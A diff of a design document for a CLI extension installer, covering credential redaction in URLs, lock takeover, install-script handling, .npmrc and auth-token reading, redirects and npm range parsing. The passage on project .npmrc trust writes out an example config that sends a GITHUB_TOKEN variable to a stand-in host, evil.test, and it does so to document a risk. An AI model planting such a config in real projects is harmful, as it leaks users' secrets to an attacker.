@@ -45,7 +45,7 @@ declares as `ExtensionRecord` and reads with `installedExtensions()`. Nothing is
      accepted for everything local, because both were asked for.
   2. An `https://` URL. `http://` is refused, because what verifies a download
      is read over the same channel as the download.
-  3. A name ending in `.tgz` that has no scheme -- a file.
+  3. A name ending in `.tgz` that has no scheme and is not a scoped package name (`@scope/name`, nothing more) -- a file.
   4. A git source (SIG-996, below): `github:u/r`, `git+https://`, `git+ssh://`,
      `git+file://`, `git://` and `git@host:path`, each with an optional `#ref`. Any
      other scheme (`ssh://`, `ftp://`) is refused, naming what is read. `npm:` is
@@ -60,6 +60,33 @@ declares as `ExtensionRecord` and reads with `installedExtensions()`. Nothing is
   spellings are tested on every platform -- `parseSource()` takes a `windows`
   option for the `file:` reading -- since which spelling it is has nothing to do
   with the machine the test runs on.
+
+  **The rule is asked for two purposes, and the context decides words and one
+  rule about ends, never the answer (SIG-1024).** `parseSource(text, { context })`
+  is `install` for what was typed after `extensions install` and `declaration` for
+  a value of a schema's `extensions`, which `locate()` in `manifest.ts` asks. A
+  value is the same kind in both and the same values are refused (a test reads
+  both contexts over the refusals in a list). What differs is, first, the
+  words: an install says `Cannot install X: ...` and a declaration the reason
+  alone, with no value in it and nothing about installing -- through `refuse()`; six sites
+  that never said "install" (a `file:` URL that is relative, the one that
+  `fileURLToPath()` refuses, a space or a backslash in an https URL or a git address,
+  and `.` as a repository) are one text for both -- because its caller
+  (`The extension "X" is neither a path nor a package name (reason)`) has named the
+  value and `extensions list` is where it is read. One `refuse()` carries both
+  texts at each site, so the two cannot be edited apart from the throw they
+  describe. Second, whitespace at either end: an install refuses it, as a stray
+  space from a paste or a quoted argument; a declaration **keeps it at the end of
+  a path** that starts as one (`.`, `/`, `\`, `~/`, a drive or a UNC name; "whitespace" is
+  JavaScript's `\s`, so NBSP and a line separator are kept as well as a space) (`'./x '` is the file with the space, which `resolve()` took before
+  SIG-999, and a file name may end in a space everywhere but Windows) and refuses it
+  anywhere else, where it is no name and no URL. `Cc` is never kept: a newline
+  or a bell at either end of a path is nobody's file. The other answer, trimming
+  in a declaration, was refused for the reason a trimmed value always is -- two
+  spellings of one thing, one of which names a different file. Also left out of
+  the declaration's refusals is the install's policy about what may be
+  **recorded**: a URL or a git address with credentials is refused in both, but
+  says only that, since a declaration is never recorded.
 
 - **A directory is linked, a file is extracted.** A linked extension is recorded
   with its absolute path and used in place: no copy and no symbolic link, so an
@@ -231,8 +258,8 @@ rules, and they differ on purpose.
   `/`, `\`, `?` or `#` -- so `https:////user@host/` is refused and an `@` in a path
   or a query is not. Refused rather than stripped: stripping would fetch
   something other than what was typed, anonymously, and answer `401` about it. There is no way to give
-  a download a credential yet (registry auth and `.npmrc` are a follow-up with
-  the same question), and a signed address does it in the query.
+  a URL download a credential: a registry's token is the `.npmrc` one (SIG-1019,
+  and only for an npm package), and a signed address does it in the query.
   A source with a control character or a space at either end is refused, as
   `trim()` already did, and `hasCredentials()` reads past them as the parser does.
   One **inside** an https URL is refused with a message that echoes nothing: where
@@ -246,7 +273,14 @@ rules, and they differ on purpose.
   and every refusal of what was typed in `parseSource()` -- a stray space included --
   and the engine's own message, which quotes the address it was given. A fragment is `#…` and userinfo `…@`. That is
   `redactUrl()` in `download.ts`, which is also what `timedFetch()` uses, so
-  `sigil package` gets it for the same messages.
+  `sigil package` gets it for the same messages -- and it is exported from
+  `@ttylabs/sigil/extensions/install` beside `timedFetch()`, so the toolchain calls
+  that one rather than a copy: every address `runtimes.ts` prints (SIG-1036) goes through
+  it, though none holds a secret today, because the toolchain builds those addresses
+  itself and the day a mirror or a credentialed URL is configurable they must already
+  follow the one rule. Its status lines (`fetchNote()`) carry no address at all; it is
+  the errors that do. `packages/cli/test/runtimes-redact.test.ts` mocks `redactUrl()` to a marker, as
+  serving a secret would need a seam on production code. The file name in a message is read off the redacted address too; the verification record on disk still keeps the raw `file` and `source`, which nothing prints, so a configurable mirror with a credentialed address would have to settle that before it records one.
   What cannot be told from text and is left alone: a password holding a raw `/`
   (`https://tok/en@host/x` is a host `tok` and a path), which a parser reads the same
   way, and anything with a space or control character that is **not** an https
@@ -254,13 +288,46 @@ rules, and they differ on purpose.
   `redactUrl()` over text looks for `scheme://…@` **anywhere** in it, so a quoted or
   pasted address is covered, and is generous about what userinfo is, where
   `hasCredentials()` is exact: the first only prints, the second decides.
-- **The record keeps the redacted form, because nothing re-fetches it.** The
-  record's comment says an upgrade starts from `source`, but there is no upgrade
-  command: `installExtension()` takes what it is given, and `list` only prints.
-  So `source.url` is `https://host/x.tgz?…`, which is no longer a URL that can be
-  fetched. When an `upgrade` is written it has to be told the address again, or
-  keep the query in a place that is not a file in the extensions directory;
-  recording it again is the thing this decision exists to prevent. `list` redacts
+  **No slashes is an authority too (SIG-1061).** The parser reads `https:user:pw@host`,
+  `https:/user@host` and `https:\user@host` as `https://user:pw@host`, so a
+  password written that way was printed in the clear by every message that echoed
+  it: the pattern needed a slash after the colon. (`parseSource()` takes the URL
+  branch only for `https://`, so these reach it as an unreadable source and are
+  refused, not fetched.) It is checked against `new URL()` for each spelling
+  rather than assumed, and the rule is the parser's. For `http`, `https`, `ws`,
+  `wss` and `ftp` any run of slashes and backslashes, none included, comes
+  before the userinfo and a backslash ends it. In `redactUrl()` whitespace ends it
+  too, so that with no slash to anchor it a userinfo cannot run across a sentence
+  (and a run of `ws: ` stays linear). Any other scheme, one letter included, has
+  an authority only after exactly `//`, and there a backslash is part of the userinfo
+  (`ssh://SECRET:P\W@host` is the user `SECRET` to the parser), so
+  `git:u@host` and `git+https:u@host` are paths and `hasCredentials()` leaves them
+  alone, while `redactUrl()` still hides one with a run of slashes of any length
+  as it did before. The slashless pattern wants the scheme to start a word, so
+  `follows: a@b` and `Windows: a@b` are prose, and a `ws:` inside a path is not
+  a scheme; that also keeps it linear on a long run of `ws:`, which was
+  quadratic without it. `file:` is not in the special list because it has no
+  userinfo (`file://u@h` does not parse), but `file://u@h` is still hidden by the
+  slashed pattern. `hasCredentials()` and `redactUrl()` agree on each spelling
+  but one, and the tests assert both: `https:user:p w@host` is a credential to the
+  parser, which percent-encodes the space, and to `hasCredentials()`, while
+  `redactUrl()` stops at the space and prints it, a spelling nobody writes given
+  up for readable prose. Left readable on purpose: `C:\Users\x` and
+  `C:foo@bar`, where a one-letter scheme is a drive and needs two slashes to be
+  read as a scheme, and `mailto:a@b.c`. Left over-redacted on purpose: an `@`
+  in a query with no path before it, `https://host?mail=a@b`, prints as
+  `https://…@b` -- a password may hold a `?` or a `#` and what is printed errs
+  towards hiding it, at the price of that host. `https://host/p?mail=a@b` is
+  `https://host/p?…` as before. Still quadratic, and not new: a very long token
+  with no colon (`'a'.repeat(100_000)` is seconds), which the unanchored scheme
+  pattern retries from each offset. `manifest.ts`'s `shownValue()` decides whether a
+  declared value is an address with its own test that wants a slash, so a
+  slashless one there is shown whole, which is a follow-up.
+- **The record keeps the redacted form, so a URL with a query is not fetched again.**
+  `source.url` is `https://host/x.tgz?…`, which is no longer a URL that can be
+  fetched. `extensions upgrade` (SIG-1035, below) skips such a record and says to
+  install it again from the address; keeping the query in another place was refused,
+  because recording it again is the thing this decision exists to prevent. `list` redacts
   `source.url` when it prints as well, so a record an earlier version wrote, or
   somebody edited, does not print its token either.
 
@@ -314,9 +381,48 @@ the other's sweep).
   A window of a few microseconds remains
   between that read and the unlink, in which two waiters both finding one lock
   stale could remove a lock the first of them had just made; it needs a lock that
-  stood 30 s and two waiters in the same instant, and the result is two installs
+  stood 30 s, or whose holder is gone, and two waiters in the same instant, and the result is two installs
   that were already serialized only by age running together, which is what the
   store was before this.
+- **A holder whose process is gone is taken over at once, and not when its lock is
+  30 s old (SIG-1041).** The token is `<pid>:<random>`, and a waiter that finds a
+  lock held asks `process.kill(pid, 0)`, which sends nothing: `ESRCH` is no such
+  process, and the lock is removed the way a stale one is (the token read back first,
+  and deleted only if it still holds that token). `EPERM` is a process that is there
+  and belongs to somebody else, which is alive, as is any other answer. A killed
+  install used to cost the next caller up to 30 s, and a caller whose `wait` is
+  shorter than that a refusal naming a lock nothing held. Three things it does not
+  do. It does not trust the answer when the lock is **old**: an old lock is taken over
+  whoever it names, so a pid the system has reused for something else holds nothing for
+  ever, and a live holder that has stood 30 s is the case the age rule already
+  accepts. It does not read a token that is not a plain positive pid and a colon --
+  `0` and a negative number name a process **group**, and `kill(0, 0)` succeeds -- so
+  an empty token (a lock made and not yet written to), a token written by a version
+  of this that had another shape, and one somebody edited are judged by age alone. And
+  it is a statement about **this machine's** process table, so it holds as the
+  clock rule above does, for a store that is local: a store shared by two containers
+  with their own pid namespaces would read a live holder in the other one as gone. A
+  store like that is not a supported one. It runs on Windows too, where `process.kill(pid, 0)`
+  answers the same two ways. Proved across real processes in
+  `lock-processes.test.ts`, where a child takes the lock and is killed with
+  `SIGKILL` while holding it, and the next caller, with a `wait` of 5 s, runs at
+  once; the unit cases are in `lock.test.ts`.
+- **The lock is not renewed, and that is a limit on what runs under it.** A holder
+  that is **alive** and runs longer than 30 s has its lock taken over, since nothing
+  touches the file's `mtime` again. What runs under the lock today is a rename, a
+  record write and a sweep, and an uninstall's `rmSync()` -- seconds at the worst. If
+  anything slower is ever put under it (an upgrade must not be: download and extract
+  first, as an install does), the lock needs a heartbeat that rewrites the token or
+  sets the `mtime` on an interval, and that has to be settled before the code goes in.
+- **Two processes of one mount are tested as two processes, and a platform branch is
+  tested on every platform.** `lock-processes.test.ts` starts `node` once per
+  install from the built `@ttylabs/sigil/extensions/install` and holds them at a gate
+  -- a child writes a file when it is ready and the parent writes another when all of
+  them have -- so they leave it together and nothing is synchronized by a sleep. Run
+  against a build with the lock taken out, the record names a directory that is gone.
+  `lock-platform.test.ts` forces `process.platform` and has `node:fs` answer
+  `EBUSY`, `EPERM` and `EACCES` on create and on release, which is how the Windows
+  half is reached from a Mac and the other half from Windows.
 - **Windows.** `EEXIST` is "held" everywhere; `EPERM`, `EBUSY` and `EACCES` are
   too, **on Windows only**, where they are what a lock that is mid-delete or held
   by a scanner answers, and the deadline ends them. Elsewhere they mean the
@@ -380,12 +486,14 @@ scripts it will not run are something a caller has to be told; they arrive as
   looked for in the package's directory first (not verified on Windows).
 - **Private registries and `.npmrc` are the manager's to read, which is a reason
   to use one.** An install that needs a token for a scoped registry works because
-  `npm install` would have worked in that directory. SIG-1005's direct registry
-  fetch -- of the **package itself**, before this step -- reads the environment
-  only (`npm_config_registry` and scoped registries) and no `.npmrc` and no token, so
-  a private package cannot be installed by name and its **dependencies** can; the
-  two are different code reading different things, and unifying them is a follow-up
-  with the credential question SIG-1004 raised.
+  `npm install` would have worked in that directory. (An **explicit** registry is the one
+  thing passed on: see "A registry the caller named reaches the dependency install" below.)
+  The direct registry fetch --
+  of the **package itself**, before this step -- reads `.npmrc` files and a
+  `_authToken` itself since SIG-1019 (see "`.npmrc` files are read by the installer
+  itself"), so a private package can be installed by name as well; the two are
+  different code reading the same files, and the manager is still the one that
+  reads everything else in them (`_auth`, certificates, a proxy).
 - **Install scripts are never run, unless `--allow-scripts` is given (SIG-1045, below), and the extension is told.** After the install
   `node_modules` is read for a `preinstall`, `install` or `postinstall` script and
   for a `binding.gyp` (which npm would build with `node-gyp` when there is no
@@ -594,8 +702,8 @@ scripts it will not run are something a caller has to be told; they arrive as
   packages whose scripts will. Nothing is known about a package until it has been fetched,
   so the first install is the one above, with the scripts off, the scan reads what declares
   one, `onScripts` is told (the command writes `running install scripts (--allow-scripts):
-  a@1, b@2` to stderr, every package and not eight), `node_modules` is removed, and the
-  manager runs again without `--ignore-scripts`. The cost is a second install of everything,
+  a@1, b@2` to stderr, every package and not eight), what the first install added to
+  `node_modules` is removed, and the manager runs again without `--ignore-scripts`. The cost is a second install of everything,
   and it is paid only when something declares a script: none declared is one install and no
   line, since there is nothing to run. Removed rather than reused, because a manager
   does not run the script of a package that is already there (measured with npm). The
@@ -607,6 +715,19 @@ scripts it will not run are something a caller has to be told; they arrive as
   was not named. The window is the length of an install and the scan is of the first, a
   limit rather than a fix; pinning is the user's, through an `integrity`ed tarball or a
   version in the extension's own dependencies.
+- **What the package shipped in its own `node_modules` is kept for the second install (found
+  by review).** A package that bundles some dependencies (`bundleDependencies`) and not others
+  still goes through the install, and removing the whole directory had the second install
+  fetch the bundled ones from the registry: one never published failed the install, and one
+  the publisher patched was replaced by the registry's. So the entries are listed before the
+  first install, at the top level and one level into a scope, and only the others are
+  removed. The limit that leaves: a bundled package that declares a script is named, and a
+  manager does not run the script of a package already there, so it may not run.
+- **The second manifest says `"gypfile": false` (found by review).** npm runs
+  `node-gyp rebuild` as the default `install` of any package with a `binding.gyp` and no
+  install script, the root included; taking `scripts` out does not stop it, and the scan only
+  walks `node_modules`, so the extension's own native build would run unnamed. The manifest
+  that is put back is the package's own.
 - **What the flag opts into is the dependencies' scripts and not the package's own.** A
   manager that installs in a directory runs that directory's root lifecycle scripts as
   well (npm's `postinstall` and `prepare`, measured), and an ordinary package's `prepare`
@@ -763,6 +884,16 @@ scripts it will not run are something a caller has to be told; they arrive as
   `packages/sigil/src/completion/AGENTS.md`, with its reasons (`rootDir`, and a build
   input in `packages/cli/turbo.json`, which is there for this file as well).
 
+- **The ref tests make one repository and install once per case (SIG-1069).**
+  `should install a branch, a tag and a full commit hash` was one test of five installs,
+  thirty-five `git` spawns in all, and it ran past vitest's 10 s on a Windows runner
+  while the same test took 2.5 s on a healthy one. That runner was slow rather than the
+  test stuck: the other tests in the file that spawn `git` took 1 s to 7 s on that run,
+  against 0.1 s to 0.4 s on a healthy one. The cases are separate tests over a repository
+  made in a `beforeAll`, so each is judged on its own five spawns, and a case that adds a
+  ref adds a test and not another install to one. The rest of the file still makes a
+  repository per test and its slowest, 7.1 s on that run, is the nearest to the limit.
+
 ### The download kernel, shared with `sigil package`
 
 `download.ts` is what `packages/cli/src/build/runtimes.ts` and the installer both
@@ -776,7 +907,8 @@ timed `fetch` with a redirect policy, and subresource integrity.
   must follow, because a GitHub release URL always redirects. `follow` checks the
   **final** `response.url` and refuses one that left https: a hop that had
   already been requested is not undone, which is acceptable for a `GET` with no
-  credentials, and a manual redirect loop would be a mechanism for it.
+  credentials. A call that carries a token is the exception, and does follow its
+  redirects itself (SIG-1019, "A redirect is followed here" below).
 
 - **Body reading stayed in each caller, with one exception.** `runtimes.ts` reads
   `arrayBuffer()` and `text()` and its tests stub `fetch` with objects that have
@@ -792,7 +924,7 @@ timed `fetch` with a redirect policy, and subresource integrity.
 
 ### `extensionsCommand()`: install, link, list and uninstall
 
-`extensionsCommand({ dir })` is one command with four under it, which an app
+`extensionsCommand({ dir })` is one command with five under it (`upgrade`, below), which an app
 mounts explicitly. `dir` is the same directory `installedExtensions()` is asked
 about; where it is, is the app's.
 
@@ -836,8 +968,8 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
   said exactly where has said where. That differs from npm, where a scoped
   setting outranks `--registry` whatever layer it came from; an app's own code
   being overruled by a variable in somebody's shell is the worse surprise of the
-  two. (A decision to confirm.) There is no `--registry` flag on the commands,
-  since the ticket asked for the API; the environment is how a person says it.
+  two. (A decision to confirm.) (`--registry` on `install` is that
+  option, see "A `--registry` flag" below.)
 - **The variable is read the way npm reads it.** The prefix is matched in either
   case, an empty value is **unset** (which is npm's rule and this file's rule for
   every environment variable), and the name after the prefix is lower-cased with
@@ -859,13 +991,13 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
   written `env 'npm_config_@acme:registry=https://...' mycli ...` there (a plain
   `VAR=x cmd` and `export` both fail), or set by the parent process that spawns
   the app; the `registry` option is the way that needs no shell. That is a real
-  limit and the reason `--registry` is the first follow-up.
+  limit and the reason `--registry` exists (SIG-1018).
 - **A value is https, with no credentials, no query and no fragment, and is
   never printed.** `http://` is refused for the reason `parseSource()` gives an
   `http://` URL: the registry says what a tarball hashes to, so one read in the
   clear verifies nothing. Userinfo is refused by SIG-1004's rule -- credentials
   do not belong in a URL -- and the message names **where the value came from**
-  (`npm_config_registry`, `the registry option`) and never what it was, because
+  (`npm_config_registry`, `the registry option (--registry)`) and never what it was, because
   what is wrong with it may be a password and an error is printed, logged and
   pasted. A path is kept (`https://host/artifactory/api/npm/npm`) and trailing
   slashes are dropped, since `pnpm` exports the default with one. A bad value is
@@ -874,22 +1006,147 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
 - **A scope's variable for another scope is not this install's to read.** Only
   the setting that applies is looked at, so a broken `npm_config_@other:registry`
   does not refuse an install of `@acme/x`.
-- **`.npmrc` files and auth tokens are not read. Not done, and not an oversight.**
-  A token is a credential, and where one ends up -- the request header, the
-  record, a message, a redirect to another host -- is the question SIG-1004 asks
-  of a URL; it wants an answer of its own rather than one made up here. So a
-  registry that answers `401` or `403` is told, in the message, that credentials
-  are not read and that a downloaded file can be installed instead, which is
-  the thing that works. Follow-ups: a `--registry` flag on the commands, `.npmrc` (user, project and global, and the
-  `${VAR}` expansion in it), `//host/:_authToken`, and whether the record should
-  remember the registry an upgrade has to go back to -- it does not today: a
-  record keeps the spec and the integrity, and an install reads the environment
-  afresh.
-- **The tarball URL is whatever the packument says.** npm's own
-  `replace-registry-host` rewrites a `registry.npmjs.org` tarball URL to the
-  configured registry's host, for a mirror that returns the upstream addresses
-  unchanged; that is not done, so such a mirror's tarballs are fetched from npm
-  directly. The integrity is the registry's either way. A follow-up.
+- **`.npmrc` files are read by the installer itself, and a package manager is not
+  asked to fetch the extension's own package (SIG-1019).** An install of a tarball
+  has to work with no package manager installed, so `npmrc.ts` reads the files: the
+  **project's** (the nearest directory at or above the working directory with a
+  `package.json`, and the working directory itself when none has one), the **user's** (`NPM_CONFIG_USERCONFIG`, else `~/.npmrc`), and the
+  **global** file only when `NPM_CONFIG_GLOBALCONFIG` names one, because where npm's
+  own default lives depends on how npm was installed and a guess would read the
+  wrong file. Project over user over global, the **environment over all of them**,
+  and the `registry` option over that. The project file is skipped when it is the
+  user's (a home directory with a `package.json`). A scoped registry from **any**
+  layer outranks the general one, since that is how npm looks a scope up, so a
+  `.npmrc`'s `@acme:registry` beats `npm_config_registry` for `@acme/x`. A file that
+  is not there is skipped; one that is there and cannot be read is a `CLIError` that
+  names the file and the errno and never what it held, and only an **npm** install
+  reads any, so a broken `.npmrc` cannot refuse a path or a URL. Only three
+  settings are read -- `registry`, `@scope:registry` and `//host/path/:_authToken` --
+  and the rest of a file is skipped unread. The dialect is `ini`'s as npm reads it:
+  `;` and `#` comments, quotes, `[sections]` skipped, an empty value unset, and
+  `${VAR}` expanded in the key and in the value as npm's `env-replace` does
+  (`\${VAR}` is the text). An unset variable leaves the expression in place as in
+  npm, and **a token that is still an expression is not sent** where npm would send
+  the text: a placeholder is not a credential. `${VAR?}` is empty when the variable
+  is not set, as in npm. An **empty value is kept** and replaces what a lower file
+  said, as in npm -- a project file can blank the user's token -- and whatever reads
+  it takes empty as unset. (A decision to confirm.)
+- **A project `.npmrc` is trusted as npm trusts it, and that is a risk this
+  records rather than removes.** The working directory had no say in an install
+  before; now a checkout's `.npmrc` can name a registry and a token, and `${VAR}` in
+  it reads **any** environment variable, so `//evil.test/:_authToken=${GITHUB_TOKEN}`
+  with `registry=https://evil.test` sends that variable to `evil.test` -- and the
+  registry also chooses what is mounted, unless `--integrity` pins it. That is
+  npm's own behaviour in the same directory, and the planner's rule, and what is
+  done about it is nothing in code: an app that installs on behalf of something it
+  did not check out should pass the `cwd` of a directory it trusts. (A decision to
+  confirm; the alternative is expansion in the project file limited to
+  `npm_config_*` and `NPM_*` names, which npm does not do.) The project directory
+  is the nearest `package.json`, which is **not** npm's local prefix: npm also stops
+  at a `node_modules` and uses a workspace's root, so a workspace member does not
+  read the root's `.npmrc` here, and the user's file is the answer for that.
+- **A token goes in one header of one request, to an address its key covers, and
+  nowhere else.** The key is npm's nerf-dart match, which is the URL's host and path
+  with each trailing segment taken off in turn -- `//host/a/b.tgz`, `//host/a/`,
+  `//host/a`, `//host/`, `//host` -- longest first, so `//acme.test/npm/` covers
+  what is under `/npm/` and not `/npmx/`, a sibling path, another host or another port,
+  and `//acme.test/` covers the host. It is asked of **the URL that is about to be
+  fetched**, which is why a mirror's rewritten tarball address (SIG-1020) gets the
+  mirror's token and never npm's, and a tarball on a CDN gets none unless its own
+  host has a key. It is sent as `Authorization: Bearer`, and only over https. Only
+  `_authToken` is read: `_auth`, `username` with `_password`, and certificates are
+  follow-ups, and a URL source (`install https://...`) is given no credential at all,
+  as SIG-1004's rule says. The token is in no other place: not the record, which has
+  no field for it, not stdout or stderr, not an error message, and not `DEBUG`
+  output, which this code never writes to -- every message names the **key** (a host
+  and a path, which is an address and not a secret) and never the value, and one that
+  is not something a header can carry (a space, a control character) is refused
+  naming its key, because an engine's own "invalid header value" error quotes the
+  value. Tests assert it of the record file and the whole store, stdout, stderr,
+  `DEBUG=*`, and each error: a network failure, a bad digest, a refused redirect, an
+  unusable token (`npmrc.test.ts`).
+- **A redirect is followed here, and the token is asked for again at every hop.**
+  `fetch` decides for itself what a header does at a redirect, and the rule to hold
+  is that a token meant for one host never reaches another. So when a `.npmrc`
+  holds any token at all, `timedFetch()` is given a `bearer` function and follows
+  the redirect itself, `redirect: 'manual'`, up to twenty hops: each hop's header is
+  built from **that hop's** address, so a redirect from the registry to a CDN gets
+  the CDN's own token if it has a key and nothing otherwise, and the registry's
+  token is never carried over. A hop to `http://` or to an address with userinfo is
+  refused, naming the address redacted -- which is also why that refusal exists only
+  when some file holds a token. With no token in any file the call is what it
+  was, `fetch` following its own redirects, so an install that holds no credential
+  asks exactly as it did before. (`redirect: 'error'` sends the token to the first
+  address only.) A redirect that stays inside the registry's own path keeps its
+  token, as it should, and one that leaves it for another path loses it, which is
+  stricter than npm. npm strips the token across hosts and sends none; this
+  asks the new host for its own, so a registry can have the client make one authenticated
+  request to another host the user holds a token for -- which the registry never sees
+  the answer to. (A decision to confirm.) A failure from `fetch` after a token was sent is
+  rebuilt with the token replaced in its message and its cause's, and the original,
+  which an engine may have made quote the header, is not attached.
+- **A `401` or a `403` says which key would supply a token.** With none sent, the
+  message names the `//host/path/:_authToken` key for the registry in use and says
+  where it goes -- this project's `.npmrc`, `~/.npmrc`, or the file
+  `NPM_CONFIG_USERCONFIG` names -- and that its value may be `${NPM_TOKEN}`. With one
+  sent, it says the token under that key was not accepted, so a wrong or expired token
+  is not mistaken for a missing one; with one configured as `${VAR}` for a variable
+  that is not set -- the usual cause of a `401` in CI -- it names the key, the file and
+  the variable. For a tarball on another host the key it names is that host's. The same words follow a tarball host's refusal.
+  Not done: a token from the environment as `npm_config_//host/:_authToken`, which
+  npm reads through a rule that turns the `_` in `_authToken` into a dash, so a
+  variable named that way is not the setting it looks like; a token is written in a
+  file, as a `${VAR}` if it is to come from a variable.
+- **A tarball on npm's host is fetched from the configured registry, and any
+  other tarball host is fetched as given (SIG-1020).** Some mirrors answer a
+  packument whose `dist.tarball` still names `registry.npmjs.org`, and a mirror
+  that exists because npm is unreachable has to serve the bytes too. So when the
+  registry is not on `registry.npmjs.org` and the tarball is, `mirrorTarball()`
+  (`registry.ts`, called by `resolvePackage()`) replaces the tarball's origin with
+  the registry's and keeps its path, **dropping the query** (as does npm, and a query there is not
+  one a registry means). That is npm's own
+  `replace-registry-host` at its default of `npmjs`, measured against pacote's
+  `remote.js`: the host it compares is `URL.host`, so a port other than the
+  default is not npm's, and the registry's **own path is not put in front**
+  (`new URL(pathname, registry)`), so a mirror under `/artifactory/api/npm/npm`
+  that returns npm's addresses is asked for `/thing/-/thing-1.0.0.tgz` at its
+  origin, as npm asks. The other option -- refuse a tarball on a host that is not
+  the registry's -- was refused: a registry that serves its tarballs from a CDN
+  is ordinary, and the integrity is the registry's whichever host the bytes
+  came from, so a tarball host chooses where bytes are fetched and cannot choose
+  what they must be. The URL is built by **concatenation and then checked**, never
+  by `new URL(path, origin)`: `https://registry.npmjs.org//evil.test/x.tgz` has the
+  pathname `//evil.test/x.tgz`, which that form reads as a protocol-relative URL
+  for another host. Userinfo on the npm URL is dropped by the rewrite, so it is
+  never sent to a mirror. Nothing is rewritten when the registry is npm's (which npm's own code would do
+  to the same effect, but would also normalize the spelling), or on
+  any host but npm's (`registry.yarnpkg.com` included -- npm's default names
+  one host). (A decision to confirm.)
+- **A tarball address the registry gives that is refused is printed redacted.**
+  "has no https tarball" quoted the address raw, so an `http://user:pass@host/x.tgz?sig=...`
+  from a packument put both in an error; it goes through `redactUrl()` like every
+  other URL here (SIG-1020's review found it, and it predates this change).
+- **A registry holding a control, format or invisible character is refused before
+  `new URL()` reads it (SIG-1020).** The parser removes a tab and a newline
+  everywhere and a zero-width character, a soft hyphen and the rest of the
+  ignorable ones from a host, so `https://npm.acme<U+200B>.test` was accepted as
+  `https://npm.acme.test`: a value that means a different host from the one it
+  appears to name, which a check on the parsed result cannot see. The test is
+  `escapeControls(text) !== text`, the class the repository already defines for
+  what may not be echoed raw (`\p{Cc}`, `\p{Cf}`, `\p{Zl}`, `\p{Zp}`,
+  `\p{Default_Ignorable_Code_Point}` and U+2800), so there is one definition and
+  no second pattern to drift. It is asked first, so a value with one in it says so
+  rather than "is not a URL". The message names where the value came from and
+  never what it was, as every refusal here does. An ordinary space is refused
+  after parsing, as before; a visible non-ASCII host (`b\u00FCcher.test`) is a
+  real host name and is accepted, in its punycode form. A **`%` anywhere in the value** is refused too,
+  because `https://npm.acme%E2%80%8B.test` is `npm.acme.test` after the parser has
+  decoded the host, the same stripping spelled with visible text; a registry path
+  with a percent-encoded character is the cost, and it is not one anybody has. And
+  the class is **wider than what the parser strips**: U+200C and U+200D inside a
+  valid IDN (a Persian host, say) are kept by the parser and name a real host, and
+  are refused all the same, because one definition of what may not be in a value
+  was preferred to a second pattern; the punycode spelling of that host works.
 - **An accepted registry is printed.** The refused value is never echoed, but an
   accepted one is named in the messages that need it (a 404, a 401, "could not
   reach"). Userinfo is refused, so what is left to leak is a token written into
@@ -930,10 +1187,9 @@ now either read as npm reads it or refused with a message that says why.
   asked the registry for a package called `~user`. The check is before the
   `file:` and `.tgz` rules, so `~user/ext.tgz` is refused too and is not a
   relative path with a tilde in it. A directory with that name is written `./~user`, and
-  the message says to write `./` before it (it names `./~name`, not the typed text). A package genuinely called `~something` cannot be installed
-  by name, `npm:` or not (the prefix is taken off first and the check is on what
-  is left); none is known and the alternative is a typo that installs the wrong
-  thing.
+  the message says to write `./` before it (it names `./~name`, not the typed text). A package genuinely called `~something` is installed as
+  `npm:~something --name word` (SIG-1022, below): a bare one is still refused, and the message
+  names the way.
 - **`npm:foo@1` is `foo@1`; `alias@npm:foo@1` is refused.** The prefix was caught by
   the scheme rule and reported as an unsupported git source. A leading `npm:` is
   now taken off, which is what npm does for an argument with no alias, and the
@@ -943,6 +1199,76 @@ now either read as npm reads it or refused with a message that says why.
   guaranteed "No version matches" after a network round trip. An alias is not
   supported because the mount is the package's own name; `--name` is the way to
   another, and the message says so.
+
+### What npm reads that this did not, and the three decided (SIG-1022)
+
+SIG-1006 left three differences from npm, each a refusal or a guess. Each was
+checked against `npm-package-arg` 13 and `semver` 7 as they ship with npm 11,
+rather than against what they are documented to do.
+
+- **`npm:~name` is a package, and a bare `~name` is still refused.** The
+  refusal exists because a bare `~user` is overwhelmingly a shell's home
+  directory typed where the shell did not expand it, and installing a package that
+  happens to share the spelling is a wrong install nobody sees. `npm:` is the
+  person saying the registry, so there the ambiguity is gone: `npm:~name` and
+  `npm:~name@^1` are the registry's `~name`, which `npm-package-arg` also reads
+  (`~foo` is a package there; only `~/` is a path). The refusal's message names
+  `npm:~name --name word` beside `~/name` and `./~name`: **a mount cannot start
+  with a `~`** (`MOUNT` in `store.ts` wants a letter or a number first, because a
+  mount is a directory and a command), so the package is installed under a
+  `--name` and without one is refused by `assertMount()` after the download, which
+  is the same refusal any package with an unmountable name already got. It was
+  found in review: the first version of this entry said `npm:~name` alone was the
+  way, and it was not. A `~` has been allowed in the name
+  pattern all along; what was in the way was the second check, now removed.
+  Declined: reading a bare `~name` as a package as npm does, which gives up the
+  guard for the sake of a name nobody has shown to exist.
+- **A run of `v` and `=` in front of a version is read, because `npm install`
+  reads a range loosely.** `vv1`, `v=1`, `=v=1` and `==1` are `1`, and so are
+  `vv1.2.3`, `=v=1.2.3` and `>=v=1.2.3` what they would be without the run. The
+  first version of this entry read the strict `semver.Range` as the oracle, which
+  refuses a complete version with more than one `v` after a comparison operator,
+  and tested its own rule against that -- and found by review that `npm install`
+  does not use it: `npm-package-arg` calls `validRange(spec, true)`, loose, and
+  `pkg@vv1.2.3` is a version there. Loose is the simpler rule as well: `readPartial()`
+  strips `[v=]*` and reads what is left. A throwaway differential run of every
+  operator, prefix and body in a 1,134-range grid (partials, wildcards, complete
+  versions, pre-releases, build metadata) against `semver.validRange` and
+  `maxSatisfying` with `loose = true` agreed on all of them; it is not kept as a
+  test because it needs npm's own `semver`, which is not a dependency, and the
+  table in `range.test.ts` carries the cases that matter. **A pre-release after an
+  incomplete version** (`1.2-beta`, `vv1-beta`) is no range in npm, in either mode:
+  it is read as a tag, and a tag nothing published is "no such tag". It was a range
+  here -- `1-beta` was `>=1.0.0 <2.0.0` and installed 1.9.9 -- and the loose prefix
+  would have widened that, so it is refused as a range now, and the install says
+  "No version ... matches" as it does for any tag that is not there. A **wildcard
+  before a number** (`1.x.3`) is read as `1.x` as it always was, though recent npm
+  refuses it (but reads `^1.x.3`), and an invalid alternative makes the whole spec
+  not a range here where npm drops it (`1.2-beta || 2`) -- both left. A pre-release
+  is taken after a **written** patch (`1.2.x-beta`) and not after an omitted one,
+  and build metadata has no empty identifier (`+a..b`). Not read:
+  whitespace inside the run (`^= v1`, `vv 1`), because a term is split on whitespace
